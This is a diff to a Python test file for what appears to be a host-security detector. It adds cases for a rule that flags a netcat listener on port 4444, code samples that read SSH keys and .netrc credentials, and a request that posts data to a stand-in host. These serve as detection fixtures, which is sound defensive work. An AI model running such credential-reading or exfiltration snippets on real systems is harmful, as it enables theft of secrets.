@@ -481,6 +481,8 @@ class NoiseTest(Base):
 
     def test_puerto_de_desarrollo(self):
         listen = lambda port, scope: "RED-041" in self.fired("listening_port", Protocol="tcp", Owner="usuario", ProcessName="node.exe", LocalPort=port, Scope=scope)
+        for name, port, key in (("nc.exe", 4444, "RED-041"), ("node.exe", 8080, "RED-040")):
+            self.assertIn(key, self.fired("listening_port", Protocol="tcp", Owner="admin", ProcessName=name, LocalPort=port, Scope="red"))
         self.assertEqual([listen(54321, "local"), listen(54321, "red"), listen(4444, "local")], [False, True, True])
 
     def test_lista_de_exclusion_en_un_modulo(self):
@@ -493,7 +495,8 @@ class NoiseTest(Base):
         for more in ("print(open('/home/a/.ssh/id_rsa').read())", "if n in SKIP: shutil.copy(n, d)", "def f(n):\n    if n in SKIP:\n        return open(n).read()", "for n in SKIP: print(open(n).read())",
                      "for n in d:\n    if n not in SKIP: continue\n    open(n)", "def f(n):\n    if n in SKIP:\n        return n", "def f(n):\n    if n in SKIP:\n        return True",
                      "for n in d:\n    if n in SKIP and x: continue\n    open(n)", "x = [n for n in d if not (n not in SKIP)]", "ok = lambda n: n not in SKIP",
-                     "for n in d:\n    if n not in SKIP: pass\n    else: open(n)", "SKIP = other", "x = {open('.netrc').read()}"):
+                     "for n in d:\n    if n not in SKIP: pass\n    else: open(n)",
+                     "def f(n):\n    if n in SKIP: return False\n    return True", "try:\n    if n in SKIP: raise KeyError\nexcept KeyError: open(n)", "bad = 1\nif n not in SKIP: bad = 0", "SKIP = other", "x = {open('.netrc').read()}"):
             with self.subTest(more):
                 self.assertIn("lee_credenciales", ids(listed + more))
         self.assertIn("robo_y_envio", ids(listed + "import requests\nrequests.post('http://x.example', data=b'')"))
@@ -951,6 +954,36 @@ class IdentityTest(Base):
         rows = line(10, 1, 501, "/bin/zsh") + line(11, 10, 0, "sudo id") + line(12, 11, 0, "/usr/bin/id") + line(13, 1, 0, "/sbin/launchd") + line(14, 10, 502, "/bin/otro")
         procs = LsofCollector.parse_ps(rows, "10 /bin/zsh\n11 /usr/bin/sudo\n12 /usr/bin/id\n", 501)
         self.assertEqual({k: p["owner"] for k, p in procs.items()}, {10: "usuario", 11: "admin", 12: "admin"})
+
+    @unittest.skipUnless(Path("/proc/self/stat").exists(), "usa /proc")
+    def test_sudo_cambia_de_programa(self):
+        """Sin permiso para ver la ruta, el mismo proceso con otra orden es otro programa, aunque hayan pasado minutos."""
+        c = LinuxCollector("x", Tracker("Kali", "linux", self.store, self.det), {"interval": 1})
+        real, hide = os.readlink, lambda p, *a, **k: (_ for _ in ()).throw(PermissionError()) if str(p).endswith("/exe") else real(p, *a, **k)
+        # Python y no sh: en Alpine los dos programas serían BusyBox
+        child = subprocess.Popen([sys.executable, "-c", "import os; input(); os.execvp('sleep', ['sleep', '30'])"], stdin=subprocess.PIPE)
+        try:
+            with unittest.mock.patch("os.readlink", hide):
+                time.sleep(1)
+                c.procs = c.processes()
+                old = c.procs[child.pid]
+                old["seen"] -= 100
+                self.assertIs(c.processes()[child.pid], old)
+                child.stdin.write(b"\n")
+                child.stdin.flush()
+                time.sleep(1)
+                now = c.processes()[child.pid]
+            self.assertIsNot(now, old)
+            self.assertEqual((now["name"], now["cmd"], now["new"]), ("sleep", "sleep 30", True))
+        finally:
+            child.kill()
+            child.stdin.close()
+            child.wait()
+        same = {**NO_PROC, "name": "sudo", "path": "", "cmd": "sudo x", "raw": b"sudo x", "start": "1", "owner": "admin"}
+        c.own, c.processes = lambda current: set(), lambda: {901: {**same, "ppid": 1}, 902: {**same, "ppid": 901, "start": "2"}}
+        c.procs, c.booted = {}, True
+        c.scan()
+        self.assertEqual(len({p["id"] for p in c.procs.values()}), 2)  # sin ruta no se da por copia del padre
 
     def test_base_anterior(self):
         with temp_dir() as d:
